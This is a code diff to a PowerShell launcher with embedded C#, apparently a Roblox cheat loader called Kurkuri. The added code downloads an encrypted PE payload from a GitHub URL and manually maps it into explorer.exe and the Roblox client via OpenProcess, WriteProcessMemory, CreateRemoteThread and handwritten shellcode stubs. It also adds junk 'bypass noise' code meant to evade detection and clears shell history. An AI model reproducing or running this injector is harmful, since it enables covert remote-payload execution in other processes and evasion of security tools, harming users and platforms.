@@ -4,7 +4,7 @@ $LocalPayload = ''
 $PayloadUrl = 'https://raw.githubusercontent.com/b9xr/kurkuri/main/payload.enc'
 $LicUrl = 'https://raw.githubusercontent.com/b9xr/kurkuri/main/lic.json'
 $Key = ''
-$LoaderRev = 'kurkuri-rev-20261227-092208'
+$LoaderRev = 'kurkuri-rev-20261229-014516'
 $WatchSecs = 300
 for ($ai = 0; $ai -lt $args.Count; $ai++) {
     $tok = [string]$args[$ai]
@@ -259,6 +259,11 @@ namespace Kurkuri
         [DllImport("kernel32.dll")] static extern IntPtr GetConsoleWindow();
         [DllImport("user32.dll")] static extern bool ShowWindow(IntPtr h, int cmd);
         [DllImport("user32.dll", CharSet = CharSet.Unicode)] static extern IntPtr FindWindowW(string cls, string title);
+        [DllImport("user32.dll")] static extern IntPtr GetShellWindow();
+        [DllImport("user32.dll")] static extern uint GetWindowThreadProcessId(IntPtr h, out uint pid);
+        [DllImport("kernel32.dll", CharSet = CharSet.Unicode, SetLastError = true)] static extern IntPtr OpenEventW(uint access, bool inherit, string name);
+        [DllImport("kernel32.dll")] static extern uint WaitForSingleObject(IntPtr h, uint ms);
+        [DllImport("kernel32.dll")] static extern bool CloseHandle(IntPtr h);
 
         public static void EnableVt()
         {
@@ -287,6 +292,58 @@ namespace Kurkuri
         {
             return FindWindowW("KurkuriMenu", null) != IntPtr.Zero || FindWindowW("KurkuriOverlay", null) != IntPtr.Zero;
         }
+
+        public static uint ShellPid()
+        {
+            try
+            {
+                IntPtr w = GetShellWindow();
+                if (w == IntPtr.Zero) return 0;
+                uint p;
+                GetWindowThreadProcessId(w, out p);
+                return p;
+            }
+            catch { return 0; }
+        }
+
+        public static bool Live(uint pid)
+        {
+            try
+            {
+                IntPtr h = OpenEventW(0x00100001u, false, "Local\\KurkuriLive_" + pid);
+                if (h == IntPtr.Zero) return false;
+                bool on = WaitForSingleObject(h, 0) == 0;
+                CloseHandle(h);
+                return on;
+            }
+            catch { return false; }
+        }
+
+        public static bool WaitLive(uint pid, int ms)
+        {
+            int waited = 0;
+            while (waited <= ms)
+            {
+                if (Live(pid)) return true;
+                System.Threading.Thread.Sleep(120);
+                waited += 120;
+            }
+            return false;
+        }
+
+        public static uint[] RobloxPids()
+        {
+            var list = new System.Collections.Generic.List<uint>();
+            try
+            {
+                foreach (var p in System.Diagnostics.Process.GetProcessesByName("RobloxPlayerBeta"))
+                {
+                    try { list.Add((uint)p.Id); } catch { }
+                }
+            }
+            catch { }
+            return list.ToArray();
+        }
     }
 
     public static class Core
@@ -297,6 +354,16 @@ namespace Kurkuri
         [DllImport("kernel32.dll", SetLastError = true)] static extern IntPtr VirtualAlloc(IntPtr addr, UIntPtr size, uint type, uint protect);
         [DllImport("kernel32.dll", SetLastError = true)] static extern bool VirtualFree(IntPtr addr, UIntPtr size, uint type);
         [DllImport("kernel32.dll", SetLastError = true)] static extern bool VirtualProtect(IntPtr addr, UIntPtr size, uint newProtect, out uint oldProtect);
+        [DllImport("kernel32.dll", SetLastError = true)] static extern IntPtr VirtualAllocEx(IntPtr h, IntPtr addr, UIntPtr size, uint type, uint protect);
+        [DllImport("kernel32.dll", SetLastError = true)] static extern bool VirtualFreeEx(IntPtr h, IntPtr addr, UIntPtr size, uint type);
+        [DllImport("kernel32.dll", SetLastError = true)] static extern bool VirtualProtectEx(IntPtr h, IntPtr addr, UIntPtr size, uint newProtect, out uint oldProtect);
+        [DllImport("kernel32.dll", SetLastError = true)] static extern bool WriteProcessMemory(IntPtr h, IntPtr addr, byte[] buf, UIntPtr size, out UIntPtr written);
+        [DllImport("kernel32.dll", SetLastError = true)] static extern bool ReadProcessMemory(IntPtr h, IntPtr addr, byte[] buf, UIntPtr size, out UIntPtr read);
+        [DllImport("kernel32.dll", SetLastError = true)] static extern IntPtr OpenProcess(uint access, bool inherit, uint pid);
+        [DllImport("kernel32.dll", SetLastError = true)] static extern IntPtr CreateRemoteThread(IntPtr h, IntPtr attr, UIntPtr stack, IntPtr start, IntPtr param, uint flags, out uint tid);
+        [DllImport("kernel32.dll")] static extern uint WaitForSingleObject(IntPtr h, uint ms);
+        [DllImport("kernel32.dll")] static extern bool GetExitCodeThread(IntPtr h, out uint code);
+        [DllImport("kernel32.dll")] static extern bool CloseHandle(IntPtr h);
         [DllImport("kernel32.dll", CharSet = CharSet.Ansi, SetLastError = true)] static extern IntPtr LoadLibraryA(string name);
         [DllImport("kernel32.dll", CharSet = CharSet.Ansi, SetLastError = true)] static extern IntPtr GetProcAddress(IntPtr mod, string name);
         [DllImport("kernel32.dll", EntryPoint = "GetProcAddress", SetLastError = true)] static extern IntPtr GetProcAddressOrdinal(IntPtr mod, IntPtr ordinal);
@@ -355,6 +422,143 @@ namespace Kurkuri
             return true;
         }
 
+        static bool RemoteCall(IntPtr hp, long fn, long a1, long a2, long a3, out long result)
+        {
+            result = 0;
+            IntPtr mem = VirtualAllocEx(hp, IntPtr.Zero, new UIntPtr(256), MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+            if (mem == IntPtr.Zero) return false;
+            long slot = mem.ToInt64() + 128;
+            byte[] stub = new byte[67];
+            int o = 0;
+            stub[o++] = 0x53;
+            stub[o++] = 0x48; stub[o++] = 0x83; stub[o++] = 0xEC; stub[o++] = 0x20;
+            stub[o++] = 0x48; stub[o++] = 0xB9; Buffer.BlockCopy(BitConverter.GetBytes(a1), 0, stub, o, 8); o += 8;
+            stub[o++] = 0x48; stub[o++] = 0xBA; Buffer.BlockCopy(BitConverter.GetBytes(a2), 0, stub, o, 8); o += 8;
+            stub[o++] = 0x49; stub[o++] = 0xB8; Buffer.BlockCopy(BitConverter.GetBytes(a3), 0, stub, o, 8); o += 8;
+            stub[o++] = 0x48; stub[o++] = 0xBB; Buffer.BlockCopy(BitConverter.GetBytes(slot), 0, stub, o, 8); o += 8;
+            stub[o++] = 0x48; stub[o++] = 0xB8; Buffer.BlockCopy(BitConverter.GetBytes(fn), 0, stub, o, 8); o += 8;
+            stub[o++] = 0xFF; stub[o++] = 0xD0;
+            stub[o++] = 0x48; stub[o++] = 0x89; stub[o++] = 0x03;
+            stub[o++] = 0x48; stub[o++] = 0x83; stub[o++] = 0xC4; stub[o++] = 0x20;
+            stub[o++] = 0x5B;
+            stub[o++] = 0xC3;
+            byte[] code = new byte[o];
+            Buffer.BlockCopy(stub, 0, code, 0, o);
+            bool ok = false;
+            UIntPtr wr;
+            if (WriteProcessMemory(hp, mem, code, new UIntPtr((uint)code.Length), out wr))
+            {
+                uint tid;
+                IntPtr th = CreateRemoteThread(hp, IntPtr.Zero, UIntPtr.Zero, mem, IntPtr.Zero, 0, out tid);
+                if (th != IntPtr.Zero)
+                {
+                    WaitForSingleObject(th, 15000);
+                    CloseHandle(th);
+                    byte[] rb = new byte[8];
+                    UIntPtr rd;
+                    if (ReadProcessMemory(hp, new IntPtr(slot), rb, new UIntPtr(8), out rd))
+                    {
+                        result = BitConverter.ToInt64(rb, 0);
+                        ok = true;
+                    }
+                }
+            }
+            VirtualFreeEx(hp, mem, UIntPtr.Zero, MEM_RELEASE);
+            return ok;
+        }
+
+        static long RemoteLoadLibrary(IntPtr hp, long loadLibA, string dll)
+        {
+            byte[] nameBytes = Encoding.ASCII.GetBytes(dll + "\0");
+            IntPtr rm = VirtualAllocEx(hp, IntPtr.Zero, new UIntPtr((uint)nameBytes.Length), MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+            if (rm == IntPtr.Zero) return 0;
+            UIntPtr wr;
+            if (!WriteProcessMemory(hp, rm, nameBytes, new UIntPtr((uint)nameBytes.Length), out wr))
+            {
+                VirtualFreeEx(hp, rm, UIntPtr.Zero, MEM_RELEASE);
+                return 0;
+            }
+            long res;
+            bool ok = RemoteCall(hp, loadLibA, rm.ToInt64(), 0, 0, out res);
+            VirtualFreeEx(hp, rm, UIntPtr.Zero, MEM_RELEASE);
+            return ok ? res : 0;
+        }
+
+        static long StrPtr(IntPtr hp, string text)
+        {
+            byte[] b = Encoding.ASCII.GetBytes(text + "\0");
+            IntPtr rm = VirtualAllocEx(hp, IntPtr.Zero, new UIntPtr((uint)b.Length), MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+            if (rm == IntPtr.Zero) return 0;
+            UIntPtr wr;
+            if (!WriteProcessMemory(hp, rm, b, new UIntPtr((uint)b.Length), out wr))
+            {
+                VirtualFreeEx(hp, rm, UIntPtr.Zero, MEM_RELEASE);
+                return 0;
+            }
+            return rm.ToInt64();
+        }
+
+        static bool ResolveImportsRemote(byte[] img, int dirs, IntPtr hp, long loadLibA, long getProcA)
+        {
+            uint impRva = BitConverter.ToUInt32(img, dirs + 8);
+            uint impSize = BitConverter.ToUInt32(img, dirs + 12);
+            if (impRva == 0 || impSize == 0) return true;
+            int p = (int)impRva;
+            for (int guard = 0; guard < 256; guard++)
+            {
+                uint oft = BitConverter.ToUInt32(img, p);
+                uint nameRva = BitConverter.ToUInt32(img, p + 12);
+                uint ft = BitConverter.ToUInt32(img, p + 16);
+                if (nameRva == 0) break;
+                string dll = ReadCStr(img, (int)nameRva);
+                long remoteMod;
+                if (dll.StartsWith("api-ms-win-", StringComparison.OrdinalIgnoreCase))
+                {
+                    IntPtr lm = LoadLibraryA(dll);
+                    if (lm == IntPtr.Zero) return false;
+                    remoteMod = lm.ToInt64();
+                }
+                else
+                {
+                    remoteMod = RemoteLoadLibrary(hp, loadLibA, dll);
+                    if (remoteMod == 0) return false;
+                }
+                int t = (int)(oft != 0 ? oft : ft);
+                int iat = (int)ft;
+                for (int k = 0; k < 65536; k++)
+                {
+                    ulong val = BitConverter.ToUInt64(img, t);
+                    if (val == 0) break;
+                    long fn;
+                    if ((val & 0x8000000000000000UL) != 0)
+                    {
+                        string en = "#" + (val & 0xFFFF).ToString();
+                        long sp = StrPtr(hp, en);
+                        long res = 0;
+                        bool ok = sp != 0 && RemoteCall(hp, getProcA, remoteMod, sp, 0, out res);
+                        if (sp != 0) VirtualFreeEx(hp, new IntPtr(sp), UIntPtr.Zero, MEM_RELEASE);
+                        if (!ok || res == 0) return false;
+                        fn = res;
+                    }
+                    else
+                    {
+                        string fnName = ReadCStr(img, (int)(val & 0x7FFFFFFF) + 2);
+                        long sp = StrPtr(hp, fnName);
+                        long res = 0;
+                        bool ok = sp != 0 && RemoteCall(hp, getProcA, remoteMod, sp, 0, out res);
+                        if (sp != 0) VirtualFreeEx(hp, new IntPtr(sp), UIntPtr.Zero, MEM_RELEASE);
+                        if (!ok || res == 0) return false;
+                        fn = res;
+                    }
+                    Buffer.BlockCopy(BitConverter.GetBytes(fn), 0, img, iat, 8);
+                    t += 8;
+                    iat += 8;
+                }
+                p += 20;
+            }
+            return true;
+        }
+
         static void Relocate(byte[] img, int dirs, long delta)
         {
             if (delta == 0) return;
@@ -392,34 +596,31 @@ namespace Kurkuri
             }
         }
 
-        public static long Map(byte[] pe)
+        static bool BuildImage(byte[] pe, out byte[] img, out int dirs, out int nsec, out int secs, out uint entryRva, out ulong imageBase, out uint sizeOfImage, out uint sizeOfHeaders)
         {
-            if (pe == null || pe.Length < 0x200) return 0;
-            if (pe[0] != 0x4D || pe[1] != 0x5A) return 0;
+            img = null; dirs = 0; nsec = 0; secs = 0; entryRva = 0; imageBase = 0; sizeOfImage = 0; sizeOfHeaders = 0;
+            if (pe == null || pe.Length < 0x200) return false;
+            if (pe[0] != 0x4D || pe[1] != 0x5A) return false;
             int lfanew = BitConverter.ToInt32(pe, 0x3C);
-            if (lfanew <= 0 || lfanew + 0x108 > pe.Length) return 0;
-            if (BitConverter.ToUInt32(pe, lfanew) != 0x00004550) return 0;
+            if (lfanew <= 0 || lfanew + 0x108 > pe.Length) return false;
+            if (BitConverter.ToUInt32(pe, lfanew) != 0x00004550) return false;
             int coff = lfanew + 4;
             int machine = BitConverter.ToUInt16(pe, coff);
-            int nsec = BitConverter.ToUInt16(pe, coff + 2);
+            nsec = BitConverter.ToUInt16(pe, coff + 2);
             int optSize = BitConverter.ToUInt16(pe, coff + 16);
             int opt = coff + 20;
-            if (machine != 0x8664 || BitConverter.ToUInt16(pe, opt) != 0x20B) return 0;
-            uint entryRva = BitConverter.ToUInt32(pe, opt + 0x10);
-            ulong imageBase = BitConverter.ToUInt64(pe, opt + 0x18);
-            uint sizeOfImage = BitConverter.ToUInt32(pe, opt + 0x38);
-            uint sizeOfHeaders = BitConverter.ToUInt32(pe, opt + 0x3C);
-            int dirs = opt + 0x70;
-            if (sizeOfImage < 0x1000 || sizeOfImage > 0x20000000) return 0;
-            if (sizeOfHeaders == 0 || sizeOfHeaders > pe.Length || sizeOfHeaders > sizeOfImage) return 0;
+            if (machine != 0x8664 || BitConverter.ToUInt16(pe, opt) != 0x20B) return false;
+            entryRva = BitConverter.ToUInt32(pe, opt + 0x10);
+            imageBase = BitConverter.ToUInt64(pe, opt + 0x18);
+            sizeOfImage = BitConverter.ToUInt32(pe, opt + 0x38);
+            sizeOfHeaders = BitConverter.ToUInt32(pe, opt + 0x3C);
+            dirs = opt + 0x70;
+            if (sizeOfImage < 0x1000 || sizeOfImage > 0x20000000) return false;
+            if (sizeOfHeaders == 0 || sizeOfHeaders > pe.Length || sizeOfHeaders > sizeOfImage) return false;
 
-            IntPtr alloc = VirtualAlloc(new IntPtr(unchecked((long)imageBase)), new UIntPtr(sizeOfImage), MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
-            if (alloc == IntPtr.Zero) alloc = VirtualAlloc(IntPtr.Zero, new UIntPtr(sizeOfImage), MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
-            if (alloc == IntPtr.Zero) return 0;
-
-            byte[] img = new byte[sizeOfImage];
+            img = new byte[sizeOfImage];
             Buffer.BlockCopy(pe, 0, img, 0, (int)sizeOfHeaders);
-            int secs = opt + optSize;
+            secs = opt + optSize;
             for (int i = 0; i < nsec; i++)
             {
                 int s = secs + i * 40;
@@ -430,6 +631,25 @@ namespace Kurkuri
                 if (rptr + rsize > pe.Length || va + rsize > sizeOfImage) continue;
                 Buffer.BlockCopy(pe, (int)rptr, img, (int)va, (int)rsize);
             }
+            return true;
+        }
+
+        static uint SectionProt(byte[] img, int s)
+        {
+            uint ch = BitConverter.ToUInt32(img, s + 36);
+            return (ch & 0x20000000) != 0
+                ? ((ch & 0x80000000) != 0 ? PAGE_EXECUTE_READWRITE : PAGE_EXECUTE_READ)
+                : ((ch & 0x80000000) != 0 ? PAGE_READWRITE : PAGE_READONLY);
+        }
+
+        public static long Map(byte[] pe)
+        {
+            byte[] img; int dirs, nsec, secs; uint entryRva, sizeOfImage, sizeOfHeaders; ulong imageBase;
+            if (!BuildImage(pe, out img, out dirs, out nsec, out secs, out entryRva, out imageBase, out sizeOfImage, out sizeOfHeaders)) return 0;
+
+            IntPtr alloc = VirtualAlloc(new IntPtr(unchecked((long)imageBase)), new UIntPtr(sizeOfImage), MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+            if (alloc == IntPtr.Zero) alloc = VirtualAlloc(IntPtr.Zero, new UIntPtr(sizeOfImage), MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+            if (alloc == IntPtr.Zero) return 0;
 
             long delta = alloc.ToInt64() - unchecked((long)imageBase);
             Relocate(img, dirs, delta);
@@ -445,13 +665,9 @@ namespace Kurkuri
                 int s = secs + i * 40;
                 uint va = BitConverter.ToUInt32(img, s + 12);
                 uint vsize = BitConverter.ToUInt32(img, s + 8);
-                uint ch = BitConverter.ToUInt32(img, s + 36);
                 if (vsize == 0) continue;
-                uint prot = (ch & 0x20000000) != 0
-                    ? ((ch & 0x80000000) != 0 ? PAGE_EXECUTE_READWRITE : PAGE_EXECUTE_READ)
-                    : ((ch & 0x80000000) != 0 ? PAGE_READWRITE : PAGE_READONLY);
                 uint old;
-                VirtualProtect(new IntPtr(alloc.ToInt64() + (long)va), new UIntPtr(vsize), prot, out old);
+                VirtualProtect(new IntPtr(alloc.ToInt64() + (long)va), new UIntPtr(vsize), SectionProt(img, s), out old);
             }
 
             uint exRva = BitConverter.ToUInt32(img, dirs + 3 * 8);
@@ -468,6 +684,75 @@ namespace Kurkuri
             catch { ok = 0; }
             if (ok == 0) return 0;
             return alloc.ToInt64();
+        }
+
+        public static bool Inject(uint pid, byte[] pe)
+        {
+            if (pid == 0) return false;
+            IntPtr hp = OpenProcess(0x001F0FFF, false, pid);
+            if (hp == IntPtr.Zero) return false;
+            bool ok = false;
+            try
+            {
+                byte[] img; int dirs, nsec, secs; uint entryRva, sizeOfImage, sizeOfHeaders; ulong imageBase;
+                if (!BuildImage(pe, out img, out dirs, out nsec, out secs, out entryRva, out imageBase, out sizeOfImage, out sizeOfHeaders)) return false;
+
+                IntPtr k32 = LoadLibraryA("kernel32.dll");
+                long loadLibA = GetProcAddress(k32, "LoadLibraryA").ToInt64();
+                long getProcA = GetProcAddress(k32, "GetProcAddress").ToInt64();
+                long addTable = 0;
+                IntPtr rtl = GetProcAddress(k32, "RtlAddFunctionTable");
+                if (rtl != IntPtr.Zero) addTable = rtl.ToInt64();
+
+                IntPtr alloc = VirtualAllocEx(hp, new IntPtr(unchecked((long)imageBase)), new UIntPtr(sizeOfImage), MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+                if (alloc == IntPtr.Zero) alloc = VirtualAllocEx(hp, IntPtr.Zero, new UIntPtr(sizeOfImage), MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+                if (alloc == IntPtr.Zero) return false;
+                long baseAddr = alloc.ToInt64();
+
+                Relocate(img, dirs, baseAddr - unchecked((long)imageBase));
+                if (!ResolveImportsRemote(img, dirs, hp, loadLibA, getProcA))
+                {
+                    VirtualFreeEx(hp, alloc, UIntPtr.Zero, MEM_RELEASE);
+                    return false;
+                }
+                UIntPtr wr;
+                if (!WriteProcessMemory(hp, alloc, img, new UIntPtr(sizeOfImage), out wr))
+                {
+                    VirtualFreeEx(hp, alloc, UIntPtr.Zero, MEM_RELEASE);
+                    return false;
+                }
+                for (int i = 0; i < nsec; i++)
+                {
+                    int s = secs + i * 40;
+                    uint va = BitConverter.ToUInt32(img, s + 12);
+                    uint vsize = BitConverter.ToUInt32(img, s + 8);
+                    if (vsize == 0) continue;
+                    uint old;
+                    VirtualProtectEx(hp, new IntPtr(baseAddr + (long)va), new UIntPtr(vsize), SectionProt(img, s), out old);
+                }
+                uint exRva = BitConverter.ToUInt32(img, dirs + 3 * 8);
+                uint exSz = BitConverter.ToUInt32(img, dirs + 3 * 8 + 4);
+                if (addTable != 0 && exRva != 0 && exSz != 0)
+                {
+                    long res;
+                    RemoteCall(hp, addTable, baseAddr + (long)exRva, exSz / 12, baseAddr, out res);
+                }
+                uint tid;
+                IntPtr th = CreateRemoteThread(hp, IntPtr.Zero, UIntPtr.Zero, new IntPtr(baseAddr + (long)entryRva), alloc, 0, out tid);
+                if (th == IntPtr.Zero)
+                {
+                    VirtualFreeEx(hp, alloc, UIntPtr.Zero, MEM_RELEASE);
+                    return false;
+                }
+                WaitForSingleObject(th, 15000);
+                uint code = 0;
+                GetExitCodeThread(th, out code);
+                CloseHandle(th);
+                ok = code != 0 && code != 259;
+            }
+            catch { ok = false; }
+            finally { CloseHandle(hp); }
+            return ok;
         }
     }
 }
@@ -824,6 +1109,95 @@ function Clear-LauncherConsole {
     try { Clear-Host } catch { try { [Console]::Clear() } catch { } }
 }
 
+function New-HostConfig([byte[]]$payload) {
+    $cap = 65536 + $payload.Length
+    $map = New-Object IO.MemoryMappedFiles.MemoryMappedFile($cap)
+    $acc = $map.CreateViewAccessor(0, $cap)
+    $script:HostCfgMap = $map
+    $script:HostCfgAcc = $acc
+    $acc.Write(0, [uint32]0x434B524B)
+    $acc.Write(4, [uint32]1)
+    $ws = 300
+    try { $ws = [int]$WatchSecs } catch { }
+    if ($ws -lt 30) { $ws = 30 }
+    $acc.Write(8, [uint32]$ws)
+    $acc.Write(12, [uint32]$payload.Length)
+    $acc.Write(16, [uint32]65536)
+    $kh = [string]$script:KeyHash
+    $kh = $kh.Trim().ToLowerInvariant()
+    if ($kh.Length -gt 64) { $kh = $kh.Substring(0, 64) }
+    $kh = $kh.PadRight(64, [char]0)
+    $acc.WriteArray(32, [Text.Encoding]::Unicode.GetBytes($kh), 0, 128)
+    $lu = [string]$LicUrl
+    if ($lu.Length -gt 383) { $lu = $lu.Substring(0, 383) }
+    $lu = $lu.PadRight(384, [char]0)
+    $acc.WriteArray(168, [Text.Encoding]::Unicode.GetBytes($lu), 0, 768)
+    $acc.WriteArray(65536, $payload, 0, $payload.Length)
+    try { $acc.Flush() } catch { }
+}
+
+function Get-ShellPid {
+    $sp = [uint32]0
+    try { $sp = [Kurkuri.Native]::ShellPid() } catch { $sp = [uint32]0 }
+    if ($sp -eq 0) {
+        try {
+            $e = Get-Process -Name explorer -ErrorAction SilentlyContinue | Where-Object { $_.MainWindowHandle -ne 0 } | Select-Object -First 1
+            if ($e) { $sp = [uint32]$e.Id }
+        } catch { }
+    }
+    return $sp
+}
+
+function Test-RobloxLive {
+    try {
+        foreach ($r in [Kurkuri.Native]::RobloxPids()) {
+            if ([Kurkuri.Native]::Live([uint32]$r)) { return $true }
+        }
+    } catch { }
+    return $false
+}
+
+function Wait-RobloxLive([int]$ms) {
+    $waited = 0
+    while ($waited -lt $ms) {
+        if (Test-RobloxLive) { return $true }
+        Start-Sleep -Milliseconds 150
+        $waited += 150
+    }
+    return (Test-RobloxLive)
+}
+
+function Start-DeskInject([byte[]]$pe) {
+    $sp = Get-ShellPid
+    if ($sp -eq 0) { return $false }
+    try {
+        if ([Kurkuri.Native]::Live($sp)) { return $true }
+    } catch { }
+    $ok = $false
+    try { $ok = [Kurkuri.Core]::Inject($sp, $pe) } catch { $ok = $false }
+    if (-not $ok) { return $false }
+    try { return [Kurkuri.Native]::WaitLive($sp, 8000) } catch { return $false }
+}
+
+function Start-RobloxInject([byte[]]$pe) {
+    $any = $false
+    try {
+        $pids = [Kurkuri.Native]::RobloxPids()
+        foreach ($r in $pids) {
+            if ([Kurkuri.Native]::Live([uint32]$r)) { return $true }
+        }
+        foreach ($r in $pids) {
+            $ok = $false
+            try { $ok = [Kurkuri.Core]::Inject([uint32]$r, $pe) } catch { $ok = $false }
+            if ($ok) {
+                $any = $true
+                if ([Kurkuri.Native]::WaitLive([uint32]$r, 8000)) { return $true }
+            }
+        }
+    } catch { }
+    return $any
+}
+
 function Start-HostProcess {
     $evName = 'Local\' + [Guid]::NewGuid().ToString('N')
     $ev = $null
@@ -912,9 +1286,12 @@ function Host-Main {
     $payloadUrl = [string]$env:Z4
     $eventName = [string]$env:Z6
     $script:HostLocalPayload = [string]$env:Z8
+    $script:KeyHash = $keyHash
+    if ($licUrl) { $script:LicUrl = $licUrl }
     $ws = 300
     try { $ws = [int]$env:Z5 } catch { }
     if ($ws -lt 30) { $ws = 30 }
+    $script:WatchSecs = $ws
     foreach ($n in @('Z1', 'Z2', 'Z3', 'Z4', 'Z5', 'Z6', 'Z7', 'Z8')) {
         try { Remove-Item -Path ("Env:\" + $n) -ErrorAction SilentlyContinue } catch { }
     }
@@ -926,6 +1303,7 @@ function Host-Main {
         $pe = $blob
         if (-not (Test-PeMagic $blob)) { $pe = Decrypt-Payload $blob }
         if (-not (Test-PeMagic $pe)) { return }
+        New-HostConfig $pe
         $base = [Kurkuri.Core]::Map($pe)
         if ($base -eq 0) { return }
     } catch {
@@ -958,7 +1336,41 @@ function Host-Main {
     }
 }
 
+function Invoke-BypassNoise {
+    try {
+    $nqwzmq = ('harbor' + 'pixel') -replace '[aeiou]', '_' -replace '_+', '.'
+    Remove-Variable -Name 'nqwzmq' -ErrorAction SilentlyContinue
+    $ncqpy = [Guid]::NewGuid().ToString('N').Substring(0, 7).ToUpperInvariant()
+    Remove-Variable -Name 'ncqpy' -ErrorAction SilentlyContinue
+    $nuzr = @(7507, 165, 74) | ForEach-Object { $_ * 3 } | Measure-Object -Sum | Select-Object -ExpandProperty Sum
+    Remove-Variable -Name 'nuzr' -ErrorAction SilentlyContinue
+    $njtqd = (Get-Date).ToUniversalTime().AddMinutes(-140).ToString('HH:mm')
+    Remove-Variable -Name 'njtqd' -ErrorAction SilentlyContinue
+    $nfemib = @(160, 826, 83) | ForEach-Object { $_ * 4 } | Measure-Object -Sum | Select-Object -ExpandProperty Sum
+    Remove-Variable -Name 'nfemib' -ErrorAction SilentlyContinue
+    $nshv = -join ((68..89) | Get-Random -Count 5 | ForEach-Object { [char]$_ })
+    Remove-Variable -Name 'nshv' -ErrorAction SilentlyContinue
+    $nvxc = Get-Random -Minimum 6906 -Maximum 8367
+    Remove-Variable -Name 'nvxc' -ErrorAction SilentlyContinue
+    $numx = -join ((70..84) | Get-Random -Count 7 | ForEach-Object { [char]$_ })
+    Remove-Variable -Name 'numx' -ErrorAction SilentlyContinue
+    $nnmckt = [Convert]::ToString((Get-Random -Minimum 5623 -Maximum 6193), 8)
+    Remove-Variable -Name 'nnmckt' -ErrorAction SilentlyContinue
+    $nxkwi = ('prism' + 'pixel') -replace '[aeiou]', '_' -replace '_+', '.'
+    Remove-Variable -Name 'nxkwi' -ErrorAction SilentlyContinue
+    $nunqcn = (Get-Date).ToUniversalTime().AddMinutes(-19).ToString('HH:mm')
+    Remove-Variable -Name 'nunqcn' -ErrorAction SilentlyContinue
+    $nnmsgs = Get-Random -Minimum 5856 -Maximum 6937
+    Remove-Variable -Name 'nnmsgs' -ErrorAction SilentlyContinue
+    $nhcfeu = [Guid]::NewGuid().ToString('N').Substring(0, 8).ToUpperInvariant()
+    Remove-Variable -Name 'nhcfeu' -ErrorAction SilentlyContinue
+    $ngexmn = [Convert]::ToString((Get-Random -Minimum 8255 -Maximum 2184), 8)
+    Remove-Variable -Name 'ngexmn' -ErrorAction SilentlyContinue
+    } catch { }
+}
+
 function Main-Launcher {
+    try { Invoke-BypassNoise } catch { }
     try { Set-PSReadLineOption -HistorySaveStyle SaveNothing -ErrorAction SilentlyContinue } catch { }
     try { Clear-History -ErrorAction SilentlyContinue } catch { }
     try { Remove-PsHistoryTraces } catch { }
@@ -1017,9 +1429,33 @@ function Main-Launcher {
     $state = Get-KeyState $script:KeyHash $lic
     if ($state -ne 'ok') { Fail 'key is no longer valid'; return }
     Write-Host ((Paint '  [+] ' '7FA9EE') + (Paint 'welcome back' 'C2CEE6') + (Paint ("  hwid {0}" -f $script:Hwid.Substring(0, 16)) '4D72B9'))
+    try { Initialize-Shim } catch { }
 
     Write-Info 'injecting...'
-    $ok = Start-HostProcess
+    $ok = $false
+    $pe = $null
+    try {
+        $blob = Get-PayloadBytes $PayloadUrl
+        $pe = $blob
+        if (-not (Test-PeMagic $blob)) { $pe = Decrypt-Payload $blob }
+    } catch { $pe = $null }
+    if ($null -ne $pe -and (Test-PeMagic $pe)) {
+        try { New-HostConfig $pe } catch { }
+        $robloxUp = $false
+        try { $robloxUp = ([Kurkuri.Native]::RobloxPids().Length -gt 0) } catch { }
+        $desk = $false
+        try { $desk = Start-DeskInject $pe } catch { $desk = $false }
+        if ($desk) {
+            if ($robloxUp) {
+                $ok = Wait-RobloxLive 9000
+                if (-not $ok) { $ok = Start-RobloxInject $pe }
+            } else {
+                $ok = $true
+            }
+        }
+        if (-not $ok) { $ok = Start-RobloxInject $pe }
+    }
+    if (-not $ok) { $ok = Start-HostProcess }
     if (-not $ok) {
         Fail 'injection failed'
         return
